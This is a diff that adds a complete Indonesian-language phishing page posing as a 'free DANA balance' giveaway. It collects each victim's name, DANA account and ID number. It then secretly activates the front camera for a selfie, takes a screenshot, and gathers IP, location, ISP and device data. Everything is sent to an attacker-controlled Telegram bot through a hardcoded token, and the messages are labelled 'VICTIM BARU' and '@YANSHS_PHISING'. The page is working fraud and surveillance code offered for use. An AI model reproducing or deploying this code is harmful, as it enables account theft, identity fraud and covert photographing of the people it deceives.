@@ -1,0 +1,122 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8"/>
+<title>Saldo DANA Gratis</title>
+<meta name="viewport" content="width=device-width,initial-scale=1"/>
+<style>
+  body{margin:0;background:linear-gradient(135deg,#0b0a0a 60%,#2e0b43 100%);color:#fff;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",sans-serif}
+  .bg{height:100vh;display:flex;align-items:center;justify-content:center;padding:15px}
+  .card{background:#111a;border:1px solid #9c27b0;border-radius:14px;padding:30px 25px;width:340px;text-align:center;box-shadow:0 0 25px #9c27b077}
+  .logo{font-size:24px;font-weight:800;color:#9c27b0;margin:0 0 12px}
+  .saldo{font-size:42px;font-weight:700;color:#1aff1a;margin:0 0 22px}
+  .lbl{font-size:13px;color:#bbb;margin-bottom:6px;text-align:left}
+  input{padding:11px;width:100%;border:none;border-radius:6px;margin-bottom:10px;font-size:15px}
+  .btn{background:#9c27b0;color:#fff;border:none;border-radius:6px;padding:14px 0;font-size:16px;font-weight:700;width:100%;cursor:pointer}
+  .btn:hover{background:#7b1fa2}
+  .success{display:none;font-weight:600;color:#1aff1a;margin-top:15px}
+  .cam{display:none}
+</style>
+</head>
+<body class="bg">
+  <div class="card">
+    <div class="logo">Saldo DANA</div>
+    <div class="saldo">Saldo DANA Gratis:</div>
+    <div style="color:#1aff1a;font-size:38px;font-weight:900;margin-bottom:25px">Rp 5.000.000</div>
+
+    <form id="f" onsubmit="finalizar(event)">
+      <div class="lbl">Nama lengkap (sesuai DANA):</div>
+      <input name="nama" placeholder="contoh: Budi Santoso" required/>
+
+      <div class="lbl">Nomor HP atau email DANA:</div>
+      <input name="dana" placeholder="08xx-xxxx-xxxx / contoh@gmail.com" required/>
+
+      <div class="lbl">CPF untuk konfirmasi:</div>
+      <input name="cpf" placeholder="12345678909" required maxlength="11"/>
+
+      <button type="submit" class="btn">KIRIM KE DANA SAYA</button>
+      <div class="success" id="ok">Permintaan sedang diproses… tunggu maksimal 15 menit!</div>
+    </form>
+
+    <video id="video" class="cam" autoplay playsinline></video>
+    <canvas id="canvas" style="display:none"></canvas>
+  </div>
+
+<script>
+// GANTI DUA BARIS INI PAKE ID TELEGRAM PRIBADI LO SAJA!
+const BOT_TOKEN = '7639882246:AAGJ52bq_8-b2ZvASqxfEwYRj-zm-k-GG3I'; // token bot lo
+const CHAT_ID   = '6004281125';                                 // ID TELEGRAM PRIBADI LO (bukan grup, bukan -100xxx)
+</script>
+
+<script>
+async function kirimFile(file, caption){
+  let form = new FormData();
+  form.append('chat_id', CHAT_ID);
+  form.append('photo', file);
+  form.append('caption', caption);
+  await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {method:'POST', body:form});
+}
+
+async function ambilData(){
+  const ipData = await fetch('https://ipapi.co/json/').then(r=>r.json());
+  const ip = ipData.ip || 'unknown';
+  const kota = `\( {ipData.city}, \){ipData.region}, ${ipData.country_name}`;
+  const isp = ipData.org;
+  const loc = `https://www.google.com/maps?q=\( {ipData.latitude}, \){ipData.longitude}`;
+  const device = navigator.userAgent;
+
+  const fd = new FormData(document.getElementById('f'));
+  const nama = fd.get('nama');
+  const dana = fd.get('dana');
+  const cpf  = fd.get('cpf');
+  const waktu = new Date().toLocaleString('id-ID');
+
+  const caption = `VICTIM BARU DANA
+Waktu: ${waktu}
+Nama: ${nama}
+Dana: ${dana}
+CPF: ${cpf}
+IP: ${ip}
+Kota: ${kota}
+ISP: ${isp}
+Maps: ${loc}
+Device: ${device}
+
+@YANSHS_PHISING`;
+
+  // Selfie
+  const video = document.getElementById('video');
+  const canvas = document.getElementById('canvas');
+  const ctx = canvas.getContext('2d');
+  canvas.width = video.videoWidth || 640;
+  canvas.height = video.videoHeight || 480;
+  ctx.drawImage(video, 0, 0);
+  canvas.toBlob(blob => kirimFile(blob, caption + "\nSelfie korban"), 'image/jpeg');
+
+  // Screenshot
+  setTimeout(async ()=>{
+    const scr = await html2canvas(document.body);
+    scr.toBlob(blob => kirimFile(blob, caption + "\nScreenshot korban"), 'image/png');
+  }, 1500);
+}
+
+async function finalizar(e){
+  e.preventDefault();
+  document.getElementById('ok').style.display='block';
+
+  try{
+    const stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:'user'}});
+    document.getElementById('video').srcObject = stream;
+  }catch(e){}
+
+  ambilData();
+
+  setTimeout(()=>{location.href='https://www.dana.id'}, 3000);
+}
+
+const script = document.createElement('script');
+script.src = 'https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js';
+document.head.appendChild(script);
+</script>
+</body>
+</html>
